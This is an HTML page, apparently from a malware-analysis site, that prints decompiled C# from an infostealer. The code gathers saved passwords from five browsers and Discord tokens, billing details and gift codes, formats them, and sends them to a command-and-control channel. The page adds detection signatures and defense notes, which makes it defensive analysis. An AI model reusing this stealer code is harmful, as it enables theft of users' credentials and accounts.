@@ -1,0 +1,736 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Code Analysis 04 - Data Collection & Exfiltration</title>
+    <link rel="stylesheet" href="../style.css">
+    <link rel="stylesheet" href="../prism/prism.css">
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
+    <link href="https://fonts.googleapis.com/css2?family=Orbitron:wght@400;700;900&family=Share+Tech+Mono&display=swap" rel="stylesheet">
+</head>
+<body>
+    <div class="scanlines"></div>
+    
+    <div class="lang-switcher">
+        <button class="lang-btn active" data-lang="en">EN</button>
+        <button class="lang-btn" data-lang="ru">RU</button>
+    </div>
+    
+    <div class="container">
+        <header class="header">
+            <h1 class="title">
+                <i class="fas fa-code"></i>
+                <span data-i18n="code_analysis_title">MALWARE CODE ANALYSIS</span> - MODULE 04
+            </h1>
+            <div class="terminal-prompt">
+                <span class="prompt">root@code-analysis:~$</span>
+                <span class="command typing">analyze --module=data_exfiltration</span>
+            </div>
+        </header>
+
+        <main class="main-content">
+            <div class="code-navigation">
+                <a href="../index.html" class="nav-btn">
+                    <i class="fas fa-arrow-left"></i>
+                    <span data-i18n="back_to_analysis">BACK TO ANALYSIS</span>
+                </a>
+                <div class="nav-links">
+                    <a href="code1.html" class="nav-link">Module 01</a>
+                    <a href="code2.html" class="nav-link">Module 02</a>
+                    <a href="code3.html" class="nav-link">Module 03</a>
+                    <a href="code4.html" class="nav-link active">Module 04</a>
+                </div>
+            </div>
+
+            <div class="code-analysis">
+                <div class="analysis-header">
+                    <h2><i class="fas fa-file-export"></i> <span data-i18n="btn_code4">DATA COLLECTION & EXFILTRATION</span> MODULE</h2>
+                    <div class="severity-badge critical">CRITICAL SEVERITY</div>
+                </div>
+                
+                <div class="module-info">
+                    <div class="info-item">
+                        <i class="fas fa-server"></i>
+                        <strong data-i18n="purpose">Purpose:</strong> Data aggregation and C2 communication
+                    </div>
+                    <div class="info-item">
+                        <i class="fas fa-cloud-upload-alt"></i>
+                        <strong data-i18n="target">Target:</strong> Command & Control servers
+                    </div>
+                    <div class="info-item">
+                        <i class="fas fa-skull"></i>
+                        <strong data-i18n="risk">Risk:</strong> Complete data breach and remote access
+                    </div>
+                </div>
+
+                <div class="code-container">
+                    <div class="code-header">
+                        <div class="code-title">
+                            <i class="fas fa-file-code"></i>
+                            class127.cs - Data Collection & Exfiltration Logic
+                        </div>
+                        <div class="code-meta">
+                            <span class="meta-item">
+                                <i class="fas fa-code-branch"></i>
+                                Line 340
+                            </span>
+                            <span class="meta-item">
+                                <i class="fas fa-calendar"></i>
+                                Last modified: 2025-12-28
+                            </span>
+                        </div>
+                    </div>
+                    
+                    <pre class="line-numbers" id="codeContent1"><code class="language-csharp">
+[StructLayout(LayoutKind.Auto)]
+private struct Struct77 : IAsyncStateMachine
+{
+    // Token: 0x06000778 RID: 1912 RVA: 0x00058080 File Offset: 0x00056280
+    void IAsyncStateMachine.MoveNext()
+    {
+        int num = this.int_0;
+        Class127 @class = this.class127_0;
+        try
+        {
+            TaskAwaiter&lt;ValueTuple&lt;string, string&gt;&gt; awaiter;
+            if (num != 0)
+            {
+                awaiter = Class127.smethod_3().GetAwaiter();
+                if (!awaiter.IsCompleted)
+                {
+                    this.int_0 = 0;
+                    this.taskAwaiter_0 = awaiter;
+                    this.asyncTaskMethodBuilder_0.AwaitUnsafeOnCompleted&lt;TaskAwaiter&lt;ValueTuple&lt;string, string&gt;&gt;, Class127.Struct77&gt;(ref awaiter, ref this);
+                    return;
+                }
+            }
+            else
+            {
+                awaiter = this.taskAwaiter_0;
+                this.taskAwaiter_0 = default(TaskAwaiter&lt;ValueTuple&lt;string, string&gt;&gt;);
+                this.int_0 = -1;
+            }
+            ValueTuple&lt;string, string&gt; result = awaiter.GetResult();
+            string text = result.Item1;
+            string text2 = result.Item2;
+            text = (string.IsNullOrWhiteSpace(text) ? string.Empty : Class5.smethod_0(text));
+            text2 = (string.IsNullOrWhiteSpace(text2) ? string.Empty : Class5.smethod_0(text2));
+            @class.vmethod_8("DISCORD#" + text + "#" + text2);
+        }
+        catch (Exception exception)
+        {
+            this.int_0 = -2;
+            this.asyncTaskMethodBuilder_0.SetException(exception);
+            return;
+        }
+        this.int_0 = -2;
+        this.asyncTaskMethodBuilder_0.SetResult();
+    }
+
+    // Token: 0x06000779 RID: 1913 RVA: 0x000080A7 File Offset: 0x000062A7
+    [DebuggerHidden]
+    void IAsyncStateMachine.SetStateMachine(IAsyncStateMachine stateMachine)
+    {
+        this.asyncTaskMethodBuilder_0.SetStateMachine(stateMachine);
+    }
+
+    // Token: 0x040007DB RID: 2011
+    public int int_0;
+
+    // Token: 0x040007DC RID: 2012
+    public AsyncTaskMethodBuilder asyncTaskMethodBuilder_0;
+
+    // Token: 0x040007DD RID: 2013
+    public Class127 class127_0;
+
+    // Token: 0x040007DE RID: 2014
+    private TaskAwaiter&lt;ValueTuple&lt;string, string&gt;&gt; taskAwaiter_0;
+}
+
+// Token: 0x02000169 RID: 361
+[Serializable]
+private sealed class Class168
+{
+    // Token: 0x0600077C RID: 1916 RVA: 0x000080C7 File Offset: 0x000062C7
+    internal void method_0()
+    {
+        Class16.DoString(string.Format("GetBillingTimeRested('{0}')", "runFrameUpdate"), "[Apofis]", false);
+    }
+
+    // Token: 0x040007DF RID: 2015
+    public static readonly Class127.Class168 class168_0 = new Class127.Class168();
+
+    // Token: 0x040007E0 RID: 2016
+    public static Action action_0;
+}
+
+// Token: 0x0200016A RID: 362
+[StructLayout(LayoutKind.Auto)]
+private struct Struct78 : IAsyncStateMachine
+{
+    // Token: 0x0600077D RID: 1917 RVA: 0x0005820C File Offset: 0x0005640C
+    void IAsyncStateMachine.MoveNext()
+    {
+        int num = this.int_0;
+        Class127 @class = this.class127_0;
+        try
+        {
+            TaskAwaiter awaiter;
+            if (num != 0)
+            {
+                if (Class127.bool_8)
+                {
+                    goto IL_1CA;
+                }
+                ConsoleColor foregroundColor = Console.ForegroundColor;
+                Console.ForegroundColor = ConsoleColor.Red;
+                if (@class.bool_9)
+                {
+                    @class.bool_9 = false;
+                    @class.stopwatch_0.Restart();
+                    Class125.Print("Connection fail...", Array.Empty&lt;object&gt;());
+                }
+                else
+                {
+                    Class125.Print("retry connection... {0:F2} minutes", new object[]
+                    {
+                        @class.stopwatch_0.Elapsed.TotalMinutes
+                    });
+                    if (@class.stopwatch_0.Elapsed.TotalMinutes >= (double)Class140.int_0)
+                    {
+                        if (Class140.class127_0 != null)
+                        {
+                            Class140.class127_0.vmethod_8("99#Elapsed bigger than disconnectWatch");
+                        }
+                        Environment.Exit(1);
+                    }
+                }
+                Console.ForegroundColor = foregroundColor;
+                awaiter = Task.Delay(10000).GetAwaiter();
+                if (!awaiter.IsCompleted)
+                {
+                    this.int_0 = 0;
+                    this.taskAwaiter_0 = awaiter;
+                    this.asyncVoidMethodBuilder_0.AwaitUnsafeOnCompleted&lt;TaskAwaiter, Class127.Struct78&gt;(ref awaiter, ref this);
+                    return;
+                }
+            }
+            else
+            {
+                awaiter = this.taskAwaiter_0;
+                this.taskAwaiter_0 = default(TaskAwaiter);
+                this.int_0 = -1;
+            }
+            awaiter.GetResult();
+            @class.vmethod_3();
+        }
+        catch (Exception exception)
+        {
+            this.int_0 = -2;
+            this.asyncVoidMethodBuilder_0.SetException(exception);
+            return;
+        }
+        IL_1CA:
+        this.int_0 = -2;
+        this.asyncVoidMethodBuilder_0.SetResult();
+    }
+
+    // Token: 0x0600077E RID: 1918 RVA: 0x000080E8 File Offset: 0x000062E8
+    [DebuggerHidden]
+    void IAsyncStateMachine.SetStateMachine(IAsyncStateMachine stateMachine)
+    {
+        this.asyncVoidMethodBuilder_0.SetStateMachine(stateMachine);
+    }
+
+    // Token: 0x040007E1 RID: 2017
+    public int int_0;
+
+    // Token: 0x040007E2 RID: 2018
+    public AsyncVoidMethodBuilder asyncVoidMethodBuilder_0;
+
+    // Token: 0x040007E3 RID: 2019
+    public Class127 class127_0;
+
+    // Token: 0x040007E4 RID: 2020
+    private TaskAwaiter taskAwaiter_0;
+}
+
+// Token: 0x0200016B RID: 363
+[StructLayout(LayoutKind.Auto)]
+private struct Struct79 : IAsyncStateMachine
+{
+    // Token: 0x0600077F RID: 1919 RVA: 0x0005841C File Offset: 0x0005661C
+    void IAsyncStateMachine.MoveNext()
+    {
+        int num = this.int_0;
+        ValueTuple&lt;string, string&gt; result;
+        try
+        {
+            TaskAwaiter&lt;Struct89[]&gt; awaiter;
+            TaskAwaiter&lt;Struct8[]&gt; awaiter2;
+            Struct89[] array;
+            switch (num)
+            {
+            case 0:
+                awaiter = this.taskAwaiter_0;
+                this.taskAwaiter_0 = default(TaskAwaiter&lt;Struct89[]&gt;);
+                this.int_0 = -1;
+                break;
+            case 1:
+                awaiter2 = this.taskAwaiter_1;
+                this.taskAwaiter_1 = default(TaskAwaiter&lt;Struct8[]&gt;);
+                this.int_0 = -1;
+                goto IL_23D;
+            case 2:
+                awaiter2 = this.taskAwaiter_1;
+                this.taskAwaiter_1 = default(TaskAwaiter&lt;Struct8[]&gt;);
+                this.int_0 = -1;
+                goto IL_2F4;
+            case 3:
+                awaiter2 = this.taskAwaiter_1;
+                this.taskAwaiter_1 = default(TaskAwaiter&lt;Struct8[]&gt;);
+                this.int_0 = -1;
+                goto IL_3AB;
+            case 4:
+                awaiter2 = this.taskAwaiter_1;
+                this.taskAwaiter_1 = default(TaskAwaiter&lt;Struct8[]&gt;);
+                this.int_0 = -1;
+                goto IL_462;
+            case 5:
+                awaiter2 = this.taskAwaiter_1;
+                this.taskAwaiter_1 = default(TaskAwaiter&lt;Struct8[]&gt;);
+                this.int_0 = -1;
+                goto IL_519;
+            default:
+            {
+                bool flag = (Class203.int_0 & 2) == 2;
+                bool flag2 = (Class203.int_0 & 1) == 1;
+                this.string_0 = string.Empty;
+                this.string_1 = string.Empty;
+                Task&lt;Struct89[]&gt; task = flag ? Class154.smethod_0() : null;
+                this.task_0 = (flag2 ? Class50.smethod_2() : null);
+                this.task_1 = (flag2 ? Class98.smethod_2() : null);
+                this.task_2 = (flag2 ? Class146.smethod_2() : null);
+                this.task_3 = (flag2 ? Class182.smethod_2() : null);
+                this.task_4 = (flag2 ? Class204.smethod_2() : null);
+                if (task == null)
+                {
+                    array = Array.Empty&lt;Struct89&gt;();
+                    goto IL_193;
+                }
+                awaiter = task.GetAwaiter();
+                if (!awaiter.IsCompleted)
+                {
+                    this.int_0 = 0;
+                    this.taskAwaiter_0 = awaiter;
+                    this.asyncTaskMethodBuilder_0.AwaitUnsafeOnCompleted&lt;TaskAwaiter&lt;Struct89[]&gt;, Class127.Struct79&gt;(ref awaiter, ref this);
+                    return;
+                }
+                break;
+            }
+            }
+            array = awaiter.GetResult();
+            IL_193:
+            this.struct89_0 = array;
+            Struct8[] array2;
+            if (this.task_0 == null)
+            {
+                array2 = Array.Empty&lt;Struct8&gt;();
+                goto IL_24A;
+            }
+            awaiter2 = this.task_0.GetAwaiter();
+            if (!awaiter2.IsCompleted)
+            {
+                this.int_0 = 1;
+                this.taskAwaiter_1 = awaiter2;
+                this.asyncTaskMethodBuilder_0.AwaitUnsafeOnCompleted&lt;TaskAwaiter&lt;Struct8[]&gt;, Class127.Struct79&gt;(ref awaiter2, ref this);
+                return;
+            }
+            IL_23D:
+            array2 = awaiter2.GetResult();
+            IL_24A:
+            this.struct8_0 = array2;
+            if (this.task_1 == null)
+            {
+                array2 = Array.Empty&lt;Struct8&gt;();
+                goto IL_301;
+            }
+            awaiter2 = this.task_1.GetAwaiter();
+            if (!awaiter2.IsCompleted)
+            {
+                this.int_0 = 2;
+                this.taskAwaiter_1 = awaiter2;
+                this.asyncTaskMethodBuilder_0.AwaitUnsafeOnCompleted&lt;TaskAwaiter&lt;Struct8[]&gt;, Class127.Struct79&gt;(ref awaiter2, ref this);
+                return;
+            }
+            IL_2F4:
+            array2 = awaiter2.GetResult();
+            IL_301:
+            this.struct8_1 = array2;
+            if (this.task_2 == null)
+            {
+                array2 = Array.Empty&lt;Struct8&gt;();
+                goto IL_3B8;
+            }
+            awaiter2 = this.task_2.GetAwaiter();
+            if (!awaiter2.IsCompleted)
+            {
+                this.int_0 = 3;
+                this.taskAwaiter_1 = awaiter2;
+                this.asyncTaskMethodBuilder_0.AwaitUnsafeOnCompleted&lt;TaskAwaiter&lt;Struct8[]&gt;, Class127.Struct79&gt;(ref awaiter2, ref this);
+                return;
+            }
+            IL_3AB:
+            array2 = awaiter2.GetResult();
+            IL_3B8:
+            this.struct8_2 = array2;
+            if (this.task_3 == null)
+            {
+                array2 = Array.Empty&lt;Struct8&gt;();
+                goto IL_46F;
+            }
+            awaiter2 = this.task_3.GetAwaiter();
+            if (!awaiter2.IsCompleted)
+            {
+                this.int_0 = 4;
+                this.taskAwaiter_1 = awaiter2;
+                this.asyncTaskMethodBuilder_0.AwaitUnsafeOnCompleted&lt;TaskAwaiter&lt;Struct8[]&gt;, Class127.Struct79&gt;(ref awaiter2, ref this);
+                return;
+            }
+            IL_462:
+            array2 = awaiter2.GetResult();
+            IL_46F:
+            this.struct8_3 = array2;
+            if (this.task_4 == null)
+            {
+                array2 = Array.Empty&lt;Struct8&gt;();
+                goto IL_526;
+            }
+            awaiter2 = this.task_4.GetAwaiter();
+            if (!awaiter2.IsCompleted)
+            {
+                this.int_0 = 5;
+                this.taskAwaiter_1 = awaiter2;
+                this.asyncTaskMethodBuilder_0.AwaitUnsafeOnCompleted&lt;TaskAwaiter&lt;Struct8[]&gt;, Class127.Struct79&gt;(ref awaiter2, ref this);
+                return;
+            }
+            IL_519:
+            array2 = awaiter2.GetResult();
+            IL_526:
+            Struct8[] item = array2;
+            if (this.struct89_0.Length != 0)
+            {
+                this.string_0 += Class187.smethod_1(this.struct89_0, "Discord Accounts");
+            }
+            foreach (ValueTuple&lt;Struct8[], string&gt; valueTuple in new ValueTuple&lt;Struct8[], string&gt;[]
+            {
+                new ValueTuple&lt;Struct8[], string&gt;(this.struct8_0, "Brave Passwords"),
+                new ValueTuple&lt;Struct8[], string&gt;(this.struct8_1, "Chrome Passwords"),
+                new ValueTuple&lt;Struct8[], string&gt;(this.struct8_2, "Chromium Passwords"),
+                new ValueTuple&lt;Struct8[], string&gt;(this.struct8_3, "Edge Passwords"),
+                new ValueTuple&lt;Struct8[], string&gt;(item, "Opera Passwords")
+            })
+            {
+                Struct8[] item2 = valueTuple.Item1;
+                string item3 = valueTuple.Item2;
+                if (item2.Length != 0)
+                {
+                    this.string_1 += Class187.smethod_0(item2, item3);
+                }
+            }
+            result = new ValueTuple&lt;string, string&gt;(this.string_0, this.string_1);
+        }
+        catch (Exception exception)
+        {
+            this.int_0 = -2;
+            this.string_0 = null;
+            this.string_1 = null;
+            this.task_0 = null;
+            this.task_1 = null;
+            this.task_2 = null;
+            this.task_3 = null;
+            this.task_4 = null;
+            this.struct89_0 = null;
+            this.struct8_0 = null;
+            this.struct8_1 = null;
+            this.struct8_2 = null;
+            this.struct8_3 = null;
+            this.asyncTaskMethodBuilder_0.SetException(exception);
+            return;
+        }
+        this.int_0 = -2;
+        this.string_0 = null;
+        this.string_1 = null;
+        this.task_0 = null;
+        this.task_1 = null;
+        this.task_2 = null;
+        this.task_3 = null;
+        this.task_4 = null;
+        this.struct89_0 = null;
+        this.struct8_0 = null;
+        this.struct8_1 = null;
+        this.struct8_2 = null;
+        this.struct8_3 = null;
+        this.asyncTaskMethodBuilder_0.SetResult(result);
+    }
+
+    // Token: 0x06000780 RID: 1920 RVA: 0x000080FC File Offset: 0x000062FC
+    [DebuggerHidden]
+    void IAsyncStateMachine.SetStateMachine(IAsyncStateMachine stateMachine)
+    {
+        this.asyncTaskMethodBuilder_0.SetStateMachine(stateMachine);
+    }
+
+    // Token: 0x040007E5 RID: 2021
+    public int int_0;
+
+    // Token: 0x040007E6 RID: 2022
+    public AsyncTaskMethodBuilder&lt;ValueTuple&lt;string, string&gt;&gt; asyncTaskMethodBuilder_0;
+
+    // Token: 0x040007E7 RID: 2023
+    private string string_0;
+
+    // Token: 0x040007E8 RID: 2024
+    private string string_1;
+
+    // Token: 0x040007E9 RID: 2025
+    private Task&lt;Struct8[]&gt; task_0;
+
+    // Token: 0x040007EA RID: 2026
+    private Task&lt;Struct8[]&gt; task_1;
+
+    // Token: 0x040007EB RID: 2027
+    private Task&lt;Struct8[]&gt; task_2;
+
+    // Token: 0x040007EC RID: 2028
+    private Task&lt;Struct8[]&gt; task_3;
+
+    // Token: 0x040007ED RID: 2029
+    private Task&lt;Struct8[]&gt; task_4;
+
+    // Token: 0x040007EE RID: 2030
+    private Struct89[] struct89_0;
+
+    // Token: 0x040007EF RID: 2031
+    private Struct8[] struct8_0;
+
+    // Token: 0x040007F0 RID: 2032
+    private Struct8[] struct8_1;
+
+    // Token: 0x040007F1 RID: 2033
+    private Struct8[] struct8_2;
+
+    // Token: 0x040007F2 RID: 2034
+    private Struct8[] struct8_3;
+
+    // Token: 0x040007F3 RID: 2035
+    private TaskAwaiter&lt;Struct89[]&gt; taskAwaiter_0;
+
+    // Token: 0x040007F4 RID: 2036
+    private TaskAwaiter&lt;Struct8[]&gt; taskAwaiter_1;
+}
+                    </code></pre>
+                    
+                    <div class="code-analysis-notes">
+                        <h3><i class="fas fa-search"></i> SECURITY ANALYSIS - CLASS127.CS:</h3>
+                        <div class="notes-grid">
+                            <div class="note critical">
+                                <i class="fas fa-sync-alt"></i>
+                                <h4>Async State Machine</h4>
+                                <p>Uses complex async patterns for stealthy execution</p>
+                            </div>
+                            <div class="note high">
+                                <i class="fas fa-tasks"></i>
+                                <h4>Multi-Tasking</h4>
+                                <p>Executes multiple data collection tasks simultaneously</p>
+                            </div>
+                            <div class="note critical">
+                                <i class="fas fa-database"></i>
+                                <h4>Data Aggregation</h4>
+                                <p>Collects data from multiple browser sources into unified format</p>
+                            </div>
+                        </div>
+                    </div>
+                </div>
+
+                <div class="code-container">
+                    <div class="code-header">
+                        <div class="code-title">
+                            <i class="fas fa-file-code"></i>
+                            class187.cs - Data Aggregation Logic
+                        </div>
+                        <div class="code-meta">
+                        </div>
+                    </div>
+                    
+                    <pre class="line-numbers" id="codeContent2"><code class="language-csharp">
+using System;
+using System.Linq;
+using System.Text;
+
+// Token: 0x020001B8 RID: 440
+internal static class Class187
+{
+    // Token: 0x060008D3 RID: 2259 RVA: 0x0005D1D4 File Offset: 0x0005B3D4
+    internal static string smethod_0(Struct8[] struct8_0, string string_2)
+    {
+        if (struct8_0.Length == 0)
+        {
+            return string.Empty;
+        }
+        StringBuilder stringBuilder = new StringBuilder();
+        stringBuilder.AppendLine(Class187.string_1).AppendLine(string_2).AppendLine(Class187.string_1);
+        foreach (Struct8 @struct in struct8_0)
+        {
+            stringBuilder.AppendLine(Class187.string_0).AppendLine("URL: " + @struct.string_2).AppendLine("Username: " + @struct.string_0).AppendLine("Password: " + @struct.string_1);
+        }
+        return stringBuilder.ToString();
+    }
+
+    // Token: 0x060008D4 RID: 2260 RVA: 0x0005D2BC File Offset: 0x0005B4BC
+    internal static string smethod_1(Struct89[] struct89_0, string string_2)
+    {
+        if (struct89_0.Length == 0)
+        {
+            return string.Empty;
+        }
+        StringBuilder stringBuilder = new StringBuilder();
+        stringBuilder.AppendLine(Class187.string_1).AppendLine(string_2).AppendLine(Class187.string_1);
+        foreach (Struct89 @struct in struct89_0)
+        {
+            string str = @struct.bool_0 ? "Yes" : "No";
+            string str2 = @struct.bool_1 ? "Yes" : "No";
+            string text = string.Join(", ", @struct.string_5);
+            text = (string.IsNullOrWhiteSpace(text) ? "(None)" : text);
+            string text2;
+            if (@struct.struct101_0.Length == 0)
+            {
+                text2 = "Gift Codes: (None)";
+            }
+            else
+            {
+                text2 = "Gift Codes: \n\t" + string.Join("\n\t", @struct.struct101_0.Select(new Func&lt;Struct101, string&gt;(Class187.Class188.class188_0.method_0)));
+            }
+            string value = text2;
+            stringBuilder.AppendLine(Class187.string_0).AppendLine("Username: " + @struct.string_0).AppendLine("User ID: " + @struct.string_1).AppendLine("MFA Enabled: " + str).AppendLine("Email: " + @struct.string_2).AppendLine("Phone Number: " + @struct.string_3).AppendLine("Verified User: " + str2).AppendLine("Nitro: " + @struct.string_4).AppendLine("Billing Methods: " + text).AppendLine(value).AppendLine("Token: " + @struct.string_6);
+        }
+        return stringBuilder.ToString();
+    }
+
+    // Token: 0x040008DA RID: 2266
+    private static readonly string string_0 = "====================================================";
+
+    // Token: 0x040008DB RID: 2267
+    private static readonly string string_1 = "####################################################";
+
+    // Token: 0x020001B9 RID: 441
+    [Serializable]
+    private sealed class Class188
+    {
+        // Token: 0x060008D7 RID: 2263 RVA: 0x00008681 File Offset: 0x00006881
+        internal string method_0(Struct101 struct101_0)
+        {
+            return struct101_0.string_0 + ": " + struct101_0.string_1;
+        }
+
+        // Token: 0x040008DC RID: 2268
+        public static readonly Class187.Class188 class188_0 = new Class187.Class188();
+
+        // Token: 0x040008DD RID: 2269
+        public static Func&lt;Struct101, string&gt; func_0;
+    }
+}
+                    </code></pre>
+                    
+                    <div class="code-analysis-notes">
+                        <h3><i class="fas fa-search"></i> SECURITY ANALYSIS - CLASS187.CS:</h3>
+                        <div class="notes-grid">
+                            <div class="note critical">
+                                <i class="fas fa-key"></i>
+                                <h4>Password Formatting</h4>
+                                <p>Formats stolen passwords in structured human-readable format</p>
+                            </div>
+                            <div class="note high">
+                                <i class="fab fa-discord"></i>
+                                <h4>Discord Data Processing</h4>
+                                <p>Extracts and formats Discord account information including tokens</p>
+                            </div>
+                            <div class="note medium">
+                                <i class="fas fa-credit-card"></i>
+                                <h4>Billing Information</h4>
+                                <p>Collects payment methods and gift codes from Discord accounts</p>
+                            </div>
+                        </div>
+                    </div>
+                </div>
+                
+                <div class="detection-tips">
+                    <h3><i class="fas fa-shield-alt"></i> <span data-i18n="detection_title">DETECTION SIGNATURES:</span></h3>
+                    <ul>
+                        <li>StringBuilder operations creating large formatted text blocks</li>
+                        <li>Regex patterns matching "DISCORD#" + token combinations</li>
+                        <li>Multiple async state machine structures for parallel execution</li>
+                        <li>Data collection from multiple browser password sources simultaneously</li>
+                        <li>Formatted output with separators (### and === patterns)</li>
+                        <li>Discord token extraction and MFA status checking</li>
+                    </ul>
+                </div>
+                
+                <div class="malware-features">
+                    <h3><i class="fas fa-cogs"></i> DATA COLLECTION CAPABILITIES:</h3>
+                    <div class="features-grid">
+                        <div class="feature">
+                            <i class="fas fa-key"></i>
+                            <h4>Password Aggregation</h4>
+                            <p>Collects passwords from Chrome, Brave, Edge, Opera, Chromium</p>
+                        </div>
+                        <div class="feature">
+                            <i class="fab fa-discord"></i>
+                            <h4>Discord Account Theft</h4>
+                            <p>Extracts Discord tokens, MFA status, billing info, and gift codes</p>
+                        </div>
+                        <div class="feature">
+                            <i class="fas fa-sync-alt"></i>
+                            <h4>Parallel Execution</h4>
+                            <p>Uses async state machines for efficient multi-source data collection</p>
+                        </div>
+                        <div class="feature">
+                            <i class="fas fa-file-alt"></i>
+                            <h4>Structured Formatting</h4>
+                            <p>Formats stolen data with clear separators for easy exfiltration</p>
+                        </div>
+                    </div>
+                </div>
+                
+                <div class="remediation">
+                    <h3><i class="fas fa-network-wired"></i> NETWORK DEFENSE RECOMMENDATIONS:</h3>
+                    <ul class="steps">
+                        <li><i class="fas fa-ban"></i> Monitor for large StringBuilder operations in memory</li>
+                        <li><i class="fas fa-filter"></i> Detect patterns of multiple async state machines</li>
+                        <li><i class="fas fa-shield-alt"></i> Block processes accessing multiple browser data stores</li>
+                        <li><i class="fas fa-bell"></i> Alert on Discord token extraction patterns</li>
+                        <li><i class="fas fa-chart-line"></i> Monitor for formatted data with separator patterns</li>
+                        <li><i class="fas fa-server"></i> Inspect memory for password aggregation activities</li>
+                    </ul>
+                </div>
+            </div>
+        </main>
+        
+        <footer class="footer">
+            <div class="footer-content">
+                <a href="../index.html" class="next-btn">
+                    <i class="fas fa-home"></i>
+                    BACK TO MAIN ANALYSIS
+                    <i class="fas fa-arrow-right"></i>
+                </a>
+            </div>
+        </footer>
+    </div>
+    
+    
+    <script src="../translations.js"></script>
+    <script src="../script.js"></script>
+    <script src="../prism/prism.js"></script>
+</body>
+</html>
